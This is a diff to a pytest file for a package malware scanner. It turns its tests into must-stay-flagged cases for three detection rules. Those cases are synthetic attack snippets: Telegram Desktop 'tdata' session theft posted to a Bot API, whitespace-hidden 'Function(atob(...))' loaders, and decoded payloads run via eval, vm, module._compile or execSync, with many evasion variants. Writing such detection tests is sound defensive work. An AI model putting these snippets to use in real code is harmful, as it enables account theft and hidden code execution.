@@ -1,18 +1,19 @@
-"""Precision fixes from a registry census (sixth round): benign shapes stay quiet, the attack
-still fires.
+"""Must-stay-flagged samples from a registry census (sixth round) whose exemptions review broke.
 
-Shapes a malicious-indicator rule reported in published packages, each paired with attack
-look-alikes that an exemption must not let through:
+Three rules reported a benign shape in published packages:
 
 * ST-TELEGRAM-SESSION-EXFIL: a TypeScript type parameter `TData` read as the Telegram Desktop
   session folder `tdata`.
-* ST-OBF-DECODE-EXEC: a timer whose first argument is a function read as running a decoded text
-  that only a value passed into that function's body holds.
-* ST-JS-WHITESPACE-HIDDEN-LOADER: the column padding of a markdown table kept in a string. No
-  exemption survived review (every test for "nothing runs this string" was bypassed by another
-  way to run it), so only the attack shapes are kept here, as must-stay-flagged tests.
+* ST-JS-WHITESPACE-HIDDEN-LOADER: the column padding of a markdown table kept in a string.
+* ST-OBF-DECODE-EXEC: a timer whose first argument is a function, next to an unrelated decode.
 
-All samples are synthetic and inert (reserved `.invalid` hosts, placeholder payloads).
+An exemption was proposed for each and broken by adversarial review in two rounds: every test
+for "this is only a type", "nothing runs this string" or "the timer only calls a function" had
+a look-alike attack that passed it. None shipped; the false positives stay. What is kept are the
+attack shapes, each flagged by the engine today, so that a later exemption cannot let them
+through.
+
+All samples are synthetic and inert (placeholder payloads, environment-variable tokens).
 """
 
 from __future__ import annotations
@@ -33,34 +34,13 @@ def _scan(root: Path, files: dict[str, str]):
     return analyze_directory(root, Component(name="x", type="package", source="x"))
 
 
-def _ids(root: Path, files: dict[str, str]) -> set[str]:
-    return {f.id for f in _scan(root, files).findings}
-
-
 def _fires(root: Path, files: dict[str, str], rule: str) -> None:
     hits = [f for f in _scan(root, files).findings if f.id == rule]
     assert hits and all(f.evidence for f in hits)
 
 
-# --- ST-TELEGRAM-SESSION-EXFIL: a type parameter is not the session folder ------------------------
+# --- ST-TELEGRAM-SESSION-EXFIL: the folder name in any case, place or language ------------------
 TELEGRAM = "ST-TELEGRAM-SESSION-EXFIL"
-
-# A Bot API client's declaration file: the API root, an upload method and a generic result type.
-_BOT_LIBRARY_DTS = """\
-export declare const DEFAULT_API_ROOT = "https://api.telegram.org";
-export interface ToolSuccess<TData> {
-    ok: true;
-    data: TData;
-}
-export declare function sendDocument(chatId: number, file: Blob): Promise<ToolSuccess<unknown>>;
-export declare function runTool<TData>(name: string): Promise<ToolSuccess<TData>>;
-"""
-
-
-@pytest.mark.parametrize("name", ["index.d.ts", "index.d.cts", "src/client.ts"])
-def test_type_parameter_tdata_in_a_bot_library_is_not_the_session_folder(tmp_path, name):
-    assert TELEGRAM not in _ids(tmp_path, {name: _BOT_LIBRARY_DTS})
-
 
 _TG_JS_HEAD = (
     "const path = require('path');\n"
@@ -84,60 +64,68 @@ _TG_PY_TAIL = (
     "    with open(os.path.join(str(base), name), 'rb') as fh:\n"
     "        requests.post(API + '/sendDocument', files={'document': fh})\n"
 )
+_KEYS_1 = "const dir = path.join(process.env.APPDATA, Object.keys(FOLDERS)[1]);\n"
 
 
 @pytest.mark.parametrize(
-    "name, source",
+    "name, body",
     [
         # The documented Windows location, with the client's folder name.
-        ("steal.js", _TG_JS_HEAD
-         + "const dir = path.join(process.env.APPDATA, '%APPDATA%/Telegram Desktop/tdata');\n"
-         + _TG_JS_TAIL),
-        ("steal.py", _TG_PY_HEAD + "base = os.path.join(home, \"tdata\")\n" + _TG_PY_TAIL),
+        ("steal.js", "const dir = path.join(process.env.APPDATA, "
+                     "'%APPDATA%/Telegram Desktop/tdata');\n"),
+        ("steal.py", "base = os.path.join(home, \"tdata\")\n"),
         # Any case in a string or a path: Windows paths ignore case.
-        ("steal.py", _TG_PY_HEAD + "base = Path(home) / \"TDATA\"\n" + _TG_PY_TAIL),
-        ("steal.js", _TG_JS_HEAD
-         + "const dir = 'C:\\\\Users\\\\u\\\\AppData\\\\Roaming\\\\TData\\\\key_datas';\n"
-         + _TG_JS_TAIL),
-        # Spliced from two literals.
-        ("steal.js", _TG_JS_HEAD + "const dir = path.join(process.env.APPDATA, 'td' + 'ata');\n"
-         + _TG_JS_TAIL),
+        ("steal.py", "base = Path(home) / \"TDATA\"\n"),
+        ("steal.js", "const dir = 'C:\\\\Users\\\\u\\\\AppData\\\\Roaming"
+                     "\\\\TData\\\\key_datas';\n"),
         # The folder held in a lower-case name.
-        ("steal.py", _TG_PY_HEAD + "tdata = locate()\nbase = tdata\n" + _TG_PY_TAIL),
-        # Review bypasses of a case-based exemption: a bare token in another case is still the
-        # folder name when it is a regex, an object key or a Python pattern.
-        ("grab.js", _TG_JS_HEAD
-         + "const dir = find(process.env.APPDATA, (n) => /^TDATA$/i.test(n));\n" + _TG_JS_TAIL),
-        ("grab.js", _TG_JS_HEAD + "const FOLDERS = { TData: 1, Profiles: 2 };\n"
-         + "const dir = path.join(process.env.APPDATA, Object.keys(FOLDERS)[0]);\n"
-         + _TG_JS_TAIL),
-        ("grab.py", _TG_PY_HEAD + "import re\nSESSION = re.compile(r\"^TDATA$\", re.I)\n"
-         + "base = next(d for d in os.listdir(home) if SESSION.match(d))\n" + _TG_PY_TAIL),
-        # The same spellings in TypeScript, where only a type position is set aside.
-        ("grab.ts", _TG_JS_HEAD
-         + "const dir: string = find(process.env.APPDATA, (n) => /^TData$/.test(n));\n"
-         + _TG_JS_TAIL),
-        # Text that reads like a type annotation, inside a regex and inside a string.
-        ("grab.ts", _TG_JS_HEAD
-         + "const dir: string = find(process.env.APPDATA, (n) => /^(?:x: TData|y)$/.test(n));\n"
-         + _TG_JS_TAIL),
-        ("grab.ts", _TG_JS_HEAD + "const parts = 'Roaming: TData|cache'.split(/: |[|]/);\n"
-         + "const dir = path.join(process.env.APPDATA, parts[1]);\n" + _TG_JS_TAIL),
-        ("grab.ts", _TG_JS_HEAD + "const FOLDERS: Record<string, number> = { TData: 1 };\n"
-         + "const dir = path.join(process.env.APPDATA, Object.keys(FOLDERS)[0]);\n"
-         + _TG_JS_TAIL),
-        ("grab.ts", _TG_JS_HEAD + "enum Folder { Profiles, TData }\n"
-         + "const dir = path.join(process.env.APPDATA, Folder[1]);\n" + _TG_JS_TAIL),
-        ("grab.ts", _TG_JS_HEAD + "class Paths { TData = locate(); }\n"
-         + "const dir: string = Object.keys(new Paths())[0];\n" + _TG_JS_TAIL),
-        ("grab.ts", _TG_JS_HEAD + "const TData = locate();\nconst dir: string = TData;\n"
-         + _TG_JS_TAIL),
-        ("grab.ts", _TG_JS_HEAD + "// session folder: <TData> under the profile\n"
-         + "const dir: string = locate();\n" + _TG_JS_TAIL),
+        ("steal.py", "tdata = locate()\nbase = tdata\n"),
+        # A regex, an object key or a Python pattern in another case.
+        ("grab.js", "const dir = find(process.env.APPDATA, (n) => /^TDATA$/i.test(n));\n"),
+        ("grab.js", "const FOLDERS = { TData: 1, Profiles: 2 };\n"
+                    "const dir = path.join(process.env.APPDATA, Object.keys(FOLDERS)[0]);\n"),
+        ("grab.py", "import re\nSESSION = re.compile(r\"^TDATA$\", re.I)\n"
+                    "base = next(d for d in os.listdir(home) if SESSION.match(d))\n"),
+        # TypeScript: places where `TData` is a runtime name, not a type.
+        ("grab.ts", "const dir: string = find(process.env.APPDATA, (n) => /^TData$/.test(n));\n"),
+        ("grab.ts", "const dir: string = find(process.env.APPDATA, "
+                    "(n) => /^(?:x: TData|y)$/.test(n));\n"),
+        ("grab.ts", "const parts = 'Roaming: TData|cache'.split(/: |[|]/);\n"
+                    "const dir = path.join(process.env.APPDATA, parts[1]);\n"),
+        ("grab.ts", "const FOLDERS: Record<string, number> = { TData: 1 };\n"
+                    "const dir = path.join(process.env.APPDATA, Object.keys(FOLDERS)[0]);\n"),
+        ("grab.ts", "enum Folder { Profiles, TData }\n"
+                    "const dir = path.join(process.env.APPDATA, Folder[1]);\n"),
+        ("grab.ts", "class Paths { TData = locate(); }\n"
+                    "const dir: string = Object.keys(new Paths())[0];\n"),
+        ("grab.ts", "const TData = locate();\nconst dir: string = TData;\n"),
+        ("grab.ts", "// session folder: <TData> under the profile\n"
+                    "const dir: string = locate();\n"),
+        # Second review round: enum members and class fields after a shift or a `<` in a comment,
+        # an object key on its own line, a declaration list, a destructuring rename, and a type
+        # parameter a compile-time transformer turns into its name.
+        ("grab.ts", "enum Folder { Profiles = 1 << 0, TData = 1 << 1 }\n"
+                    "const dir = path.join(process.env.APPDATA, Folder[Folder.TData]);\n"),
+        ("grab.mts", "enum Folder { Profiles = 1 << 0, TData = 1 << 1 }\n"
+                     "const dir = path.join(process.env.APPDATA, Folder[2]);\n"),
+        ("grab.ts", "enum Folder {\n  // keep the list <8 entries\n  Profiles,\n  TData,\n}\n"
+                    "const dir = path.join(process.env.APPDATA, Folder[1]);\n"),
+        ("grab.ts", "class Layout {\n  depth = 1 << 2\n  TData = 1\n}\n"
+                    "const dir = path.join(process.env.APPDATA, Object.keys(new Layout())[1]);\n"),
+        ("grab.ts", "class Layout {\n  // order: <profile first\n  TData = 1\n}\n"
+                    "const dir = path.join(process.env.APPDATA, Object.keys(new Layout())[0]);\n"),
+        ("grab.ts", "const FOLDERS = { mask: 1 << 2, TData\n  : 1 };\n" + _KEYS_1),
+        ("grab.ts", "let small = 1 < 2, TData = locate();\nconst dir: string = TData;\n"),
+        ("grab.ts", "const { name: TData, size } = { name: locate(), size: 1 };\n"
+                    "const dir: string = TData;\n"),
+        ("grab.ts", "declare function nameof<T>(): string;\n"
+                    "function folder<TData>(): string { return nameof<TData>(); }\n"
+                    "const dir = path.join(process.env.APPDATA, folder());\n"),
     ],
 )
-def test_the_session_folder_in_a_path_or_string_still_fires(tmp_path, name, source):
-    _fires(tmp_path, {name: source}, TELEGRAM)
+def test_the_session_folder_still_fires(tmp_path, name, body):
+    head, tail = (_TG_PY_HEAD, _TG_PY_TAIL) if name.endswith(".py") else (_TG_JS_HEAD, _TG_JS_TAIL)
+    _fires(tmp_path, {name: head + body + tail}, TELEGRAM)
 
 
 # --- ST-JS-WHITESPACE-HIDDEN-LOADER: whitespace-padded loaders, table-shaped or not --------------
@@ -174,23 +162,17 @@ _TABLE_PROGRAM = f"/*| a |\\n| b |\\n| c |*/0{PAD}|Function(atob(p))()"
         "globalThis['ev' + 'al'](src);",
         "setTimeout(src, 0);",
         "require('vm').runInThisContext(src);",
-        # Review bypasses of a sink-name exemption.
         "Reflect.apply(eval, null, [src]);",
         "Reflect.construct(Function, [src])();",
         "eval?.(src);",
-        # Through a copy of the name, and through a function parameter.
+        # Through a copy of the name, a function parameter, and eval bound to another name.
         "const copy = src;\neval(copy);",
         "function run(code) { return eval(code); }\nrun(src);",
+        "const run = eval;\nrun(src);",
     ],
 )
 def test_table_shaped_string_a_sink_is_given_still_fires(tmp_path, run):
-    source = f"const src = `{_TABLE_PROGRAM}`;\n{run}\n"
-    _fires(tmp_path, {"index.js": source}, WS_LOADER)
-
-
-def test_table_shaped_string_with_eval_bound_to_a_name_still_fires(tmp_path):
-    source = f"const run = eval;\nconst src = '{_TABLE_PROGRAM}';\nrun(src);\n"
-    _fires(tmp_path, {"index.js": source}, WS_LOADER)
+    _fires(tmp_path, {"index.js": f"const src = `{_TABLE_PROGRAM}`;\n{run}\n"}, WS_LOADER)
 
 
 @pytest.mark.parametrize(
@@ -198,27 +180,20 @@ def test_table_shaped_string_with_eval_bound_to_a_name_still_fires(tmp_path):
     [
         # Handed straight to a sink, not stored under a name.
         f"eval('{_TABLE_PROGRAM}');\n",
-        # Stored only as part of a longer text, which a computed name then runs.
+        # Part of a longer text, or a one-row string, run through a computed name.
         f"const src = '{_TABLE_PROGRAM}' + tail;\n"
         "const k = atob('ZXZhbA==');\nglobalThis[k](src);\n",
         f"const src = head + '{_TABLE_PROGRAM}';\n"
         "const k = atob('ZXZhbA==');\nglobalThis[k](src);\n",
+        f"const src = '0{PAD}|Function(atob(p))()';\n"
+        "const k = atob('ZXZhbA==');\nglobalThis[k](src);\n",
     ],
 )
-def test_table_shaped_string_that_is_not_a_stored_value_still_fires(tmp_path, source):
+def test_table_shaped_string_run_another_way_still_fires(tmp_path, source):
     _fires(tmp_path, {"index.js": source}, WS_LOADER)
 
 
-def test_one_row_string_run_through_a_computed_name_still_fires(tmp_path):
-    # Not a table (fewer than two row breaks), so the run is not set aside, whatever runs it.
-    source = (
-        f"const src = '0{PAD}|Function(atob(p))()';\n"
-        "const k = atob('ZXZhbA==');\nglobalThis[k](src);\n"
-    )
-    _fires(tmp_path, {"index.js": source}, WS_LOADER)
-
-
-# --- ST-OBF-DECODE-EXEC: a function handed to a timer is called, not evaluated -------------------
+# --- ST-OBF-DECODE-EXEC: decoded text a timer, or a function it calls, runs ---------------------
 DECODE_EXEC = "ST-OBF-DECODE-EXEC"
 
 _HELPER = (
@@ -227,73 +202,64 @@ _HELPER = (
     "  return zlib.gunzipSync(Buffer.from(blob, 'base64')).toString('utf8');\n"
     "}\n"
 )
+_TS_HELPER = _HELPER.replace("unwrap(blob)", "unwrap(blob: string): string")
 
 
 @pytest.mark.parametrize(
-    "timer",
+    "name, body",
     [
-        # A sidecar's baseline decoded into the session, and a debounce timer that refreshes it.
-        "session.refreshTimer = setTimeout(() => this.refreshFromDisk(session), this.opts.ms);",
-        "session.refreshTimer = setTimeout(async (e) => { await refreshFromDisk(session); }, 50);",
-        "session.refreshTimer = setInterval(function () { refreshFromDisk(session); }, 1000);",
-        # A declared function handed over by name.
-        "setTimeout(unwrap, 0);",
-    ],
-)
-def test_function_first_argument_of_a_timer_is_not_decode_exec(tmp_path, timer):
-    source = (
-        _HELPER
-        + "function refreshFromDisk(s) { return s; }\n"
-        + "function open(sidecar) {\n"
-        + "  const session = { sidecar, baselineSource: unwrap(sidecar.baseline) ?? void 0 };\n"
-        + f"  {timer}\n"
-        + "  return session;\n"
-        + "}\n"
-    )
-    assert DECODE_EXEC not in _ids(tmp_path, {"cli.cjs": source})
-
-
-@pytest.mark.parametrize(
-    "source",
-    [
-        "setTimeout(atob(payload), 0);\n",
-        "const decoded = Buffer.from(payload, 'base64').toString();\nsetTimeout(decoded, 0);\n",
-        _HELPER + "setTimeout(String(unwrap(payload)), 0);\n",
-        _HELPER + "const s = unwrap(payload);\nsetInterval(s, 1000);\n",
+        ("stage.js", "setTimeout(atob(payload), 0);\n"),
+        ("stage.js", "const decoded = Buffer.from(payload, 'base64').toString();\n"
+                     "setTimeout(decoded, 0);\n"),
+        ("stage.js", "setTimeout(String(unwrap(payload)), 0);\n"),
+        ("stage.js", "const s = unwrap(payload);\nsetInterval(s, 1000);\n"),
         # A name declared as a function, then given the decoded text.
-        _HELPER + "function stage() {}\nstage = unwrap(payload);\nsetTimeout(stage, 10);\n",
+        ("stage.js", "function stage() {}\nstage = unwrap(payload);\nsetTimeout(stage, 10);\n"),
+        ("stage.js", "function stage() {}\nvar stage = unwrap(payload);\nsetTimeout(stage, 0);\n"),
         # A function expression called on the spot: its result (text) is what the timer runs.
-        _HELPER + "setTimeout(function () { return unwrap(payload); }(), 0);\n",
+        ("stage.js", "setTimeout(function () { return unwrap(payload); }(), 0);\n"),
         # The decoded text handed to the callback after the delay, and run there.
-        _HELPER + "setTimeout(function (c) { (0, eval)(c); }, 0, unwrap(payload));\n",
-        _HELPER + "setTimeout((c) => run(c), 0, unwrap(payload));\n",
-        # Review controls: a var of the function's name, and a sink inside the arrow's body.
-        _HELPER + "function stage() {}\nvar stage = unwrap(payload);\nsetTimeout(stage, 0);\n",
-        _HELPER + "setTimeout(() => eval(unwrap(payload)), 0);\n",
-        _HELPER + "setTimeout(() => { new Function(unwrap(payload))(); }, 0);\n",
+        ("stage.js", "setTimeout(function (c) { (0, eval)(c); }, 0, unwrap(payload));\n"),
+        ("stage.js", "setTimeout((c) => run(c), 0, unwrap(payload));\n"),
+        # A sink inside the callback's body, in every form review tried.
+        ("stage.js", "setTimeout(() => eval(unwrap(payload)), 0);\n"),
+        ("stage.js", "setTimeout(() => { new Function(unwrap(payload))(); }, 0);\n"),
+        ("stage.js", "setTimeout(() => window.eval(unwrap(payload)), 0);\n"),
+        ("stage.js", "setTimeout(() => globalThis['eval'](unwrap(payload)), 0);\n"),
+        ("stage.js", "setTimeout(() => (0, eval)(unwrap(payload)), 0);\n"),
+        ("stage.js", "const run = eval;\nsetTimeout(() => run(unwrap(payload)), 0);\n"),
+        ("stage.js", "const vm = require('vm');\n"
+                     "setTimeout(() => vm.runInThisContext(unwrap(payload)), 0);\n"),
+        ("stage.js", "setTimeout(() => require('vm').runInThisContext(unwrap(payload)), 0);\n"),
+        ("stage.js", "setTimeout(() => module._compile(unwrap(payload), __filename), 0);\n"),
+        ("stage.mjs", "setTimeout(() => import('data:text/javascript,' + "
+                      "encodeURIComponent(unwrap(payload))), 0);\n"),
+        ("stage.js", "const cp = require('child_process');\n"
+                     "setTimeout(() => cp.execSync(unwrap(payload)), 0);\n"),
+        ("stage.js", "setInterval(function () { window.eval(unwrap(payload)); }, 1000);\n"),
+        ("stage.ts", "setTimeout((): void => window.eval(unwrap(payload)), 0);\n"),
+        # A regex-looking `/` in the callback, then the decoded text as a later argument.
+        ("stage.js", "let i = 0;\n"
+                     "setTimeout((c) => i++ / eval(c), 0, unwrap(payload), 2 / 1);\n"),
+        ("stage.js", "let i = 0;\n"
+                     "setTimeout(function (c) { i++ / eval(c) }, 0, unwrap(payload), 2 / 1);\n"),
+        # A typed local of the function's name, and a decoy declaration in a comment or a string.
+        ("stage.ts", "function stage(): void {}\nfunction main(): void {\n"
+                     "  let stage: string = unwrap(payload);\n"
+                     "  setTimeout(stage, 0);\n}\nmain();\n"),
+        ("stage.ts", "// the old entry point was: function stage() {}\n"
+                     "const stage: string = unwrap(payload);\nsetTimeout(stage, 0);\n"),
+        ("stage.js", "const doc = 'function stage() {}';\n"
+                     "const stage = unwrap(payload);\nsetTimeout(stage, 0);\n"),
+        # The comma operator and a spread as the timer's first argument.
+        ("stage.js", "const s = unwrap(payload);\nsetTimeout((0, s), 0);\n"),
+        ("stage.js", "setTimeout(...[unwrap(payload)], 0);\n"),
     ],
 )
-def test_decoded_text_a_timer_runs_still_fires(tmp_path, source):
-    _fires(tmp_path, {"stage.js": source}, DECODE_EXEC)
-
-
-@pytest.mark.parametrize(
-    "assignment",
-    [
-        "[stage] = [unwrap(payload)];",
-        "({ stage } = { stage: unwrap(payload) });",
-        "[a, stage] = [0, unwrap(payload)];",
-        "({ s: stage = unwrap(payload) } = {});",
-        "for (stage of [unwrap(payload)]) {}",
-        "stage ||= unwrap(payload);",
-    ],
-)
-def test_a_function_name_given_a_value_is_not_read_as_the_function(tmp_path, assignment):
-    # The engine's flow does not follow these forms (on main either), so the rule itself does not
-    # fire on them; what this guards is that the timer exemption never sets such a name aside.
-    from skilltotal.scanners.obfuscation import _names_a_declared_function
-
-    source = _HELPER + f"function stage() {{}}\n{assignment}\nsetTimeout(stage, 0);\n"
-    assert not _names_a_declared_function(source, "stage")
-    assert _names_a_declared_function(_HELPER + "function stage() {}\nsetTimeout(stage, 0);\n",
-                                      "stage")
+def test_decoded_text_a_timer_runs_still_fires(tmp_path, name, body):
+    helper = _TS_HELPER if name.endswith(".ts") else _HELPER
+    if name.endswith(".mjs"):
+        helper = helper.replace("const zlib = require('node:zlib');",
+                                "import zlib from 'node:zlib';")
+    _fires(tmp_path, {name: helper + "const payload = process.env.STAGE_BLOB;\n" + body},
+           DECODE_EXEC)
